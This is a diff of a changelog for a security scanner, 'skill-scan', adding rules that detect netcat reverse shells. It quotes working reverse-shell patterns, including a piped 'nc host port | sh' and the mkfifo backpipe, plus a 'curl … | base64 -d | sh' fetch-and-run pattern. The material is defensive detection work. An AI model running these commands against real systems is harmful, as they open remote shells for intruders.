@@ -24,6 +24,14 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   `source ~/.bashrc`), markdown blockquotes, HTML links to rc files and a foundry
   `[profile.default]` block stay clean. First-party skills are unchanged (93 files scanned by
   `--all`, 0 FAIL). (#1427)
+- **`skill-scan` catches netcat reverse shells that carry no exec flag.** Two new HIGH rules
+  flag the netcat reverse shells the `-e`/`-c` command-execution rule missed: a socket piped
+  into a bare interpreter (`nc host port | sh`, `nc host 4444 | /bin/bash`, `… | bash -i`) and
+  the classic mkfifo "backpipe" (`cat /tmp/f | /bin/sh -i 2>&1 | nc host port > /tmp/f`,
+  `nc host port < /tmp/f | /bin/sh > /tmp/f`). An interpreter handed a script file or an inline
+  `-c` program (`nc … | python3 parse.py`, `… | sh -c '<fixed>'`), a plain upload
+  (`cat log | nc host 9000`) and a port check piped to a non-shell (`nc -vz host 443 | grep open`)
+  stay clean. First-party skills are unchanged (93 files scanned by `--all`, 0 FAIL). (#1426)
 - **`skill-scan` catches base64-decoded code piped into a shell.** A new HIGH rule flags a
   `base64`/`base32` decode whose output is piped into a bare interpreter that then runs it
   (`curl … | base64 -d | sh`, `… | base64 --decode | python3`, `| bash -i`, `| sudo -E bash`,
